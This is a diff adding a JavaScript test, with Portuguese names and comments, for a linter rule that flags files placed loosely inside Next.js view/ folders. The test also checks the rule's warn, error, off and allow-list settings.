   const list = spawnSync(process.execPath, [join(import.meta.dirname, "../plugins/flow/scripts/gates.mjs"), "--list"], { cwd: d, encoding: "utf8" });
   assert.equal(JSON.parse(list.stdout).gates[0].warnOnly, true);
+});
+
+test("structure next: arquivo-solto-em-view — em view/ só *-view.tsx direto na pasta (#136, #180)", () => {
+  const rels = [
+    "features/vagas/apply/view/apply-view.tsx",
+    "features/vagas/apply/view/apply-view.test.tsx",
+    "features/vagas/apply/view/apply-view.stories.tsx",
+    "features/vagas/apply/view/__tests__/x.tsx",
+    "features/vagas/apply/view/test-utils.tsx",
+    "features/vagas/apply/view/steps/step-1.tsx",
+    "features/vagas/apply/view/steps/step-view.tsx",
+    "features/vagas/apply/view/card-view.tsx",
+    "features/blog/view/blog-list-view.tsx",
+    "features/admin/hub/view/admin-hub-view.tsx",
+    "features/account/view/no-access.tsx",
+    "features/vagas/apply/view/types.ts",
+    "src/features/home/view/home-view.tsx",
+    "src/features/home/view/hero.tsx",
+    "apps/web/features/perfil/edit/view/edit-view.tsx",
+    "features/vagas/components/organisms/job-application-form.tsx",
+    "features/vagas/components/organisms/view/x.tsx",
+    "components/organisms/view/x.tsx",
+  ];
+  const found = checkViewFiles(rels, { mode: "warn" });
+  assert.deepEqual(found.map((f) => f.file), [
+    "features/vagas/apply/view/steps/step-1.tsx",
+    "features/vagas/apply/view/steps/step-view.tsx",
+    "features/account/view/no-access.tsx",
+    "features/vagas/apply/view/types.ts",
+    "src/features/home/view/hero.tsx",
+  ]);
+  assert.ok(found.every((f) => f.rule === "arquivo-solto-em-view" && f.level === "warn"));
+  assert.match(found[0].message, /components\/<nível>/);
+  // Sinal: em mode error continua aviso, salvo regra explícita; off e allow calam.
+  assert.ok(checkViewFiles(rels, { mode: "error" }).every((f) => f.level === "warn"));
+  assert.ok(checkViewFiles(rels, { mode: "warn", rules: { "arquivo-solto-em-view": "error" } }).every((f) => f.level === "error"));
+  assert.deepEqual(checkViewFiles(rels, { mode: "error", rules: { "arquivo-solto-em-view": "off" } }), []);
+  assert.deepEqual(checkViewFiles(rels, { mode: "warn", allow: ["features/vagas/**", "features/account/**", "src/features/home/**"] }), []);
+  // Pelo checkStructure, junto das outras regras do Next.
+  const d = mkdtempSync(join(tmpdir(), "view-files-"));
+  mkdirSync(join(d, "features/o/list/view"), { recursive: true });
+  writeFileSync(join(d, "features/o/list/view/list-view.tsx"), "export const V = () => null;\n");
+  writeFileSync(join(d, "features/o/list/view/row.tsx"), "export const R = () => null;\n");
+  const r = checkStructure(d, { next: { mode: "error" } });
+  assert.deepEqual(r.findings.filter((f) => f.rule === "arquivo-solto-em-view").map((f) => f.file), ["features/o/list/view/row.tsx"]);
+  assert.equal(r.ok, true, "sinal não reprova");
 });
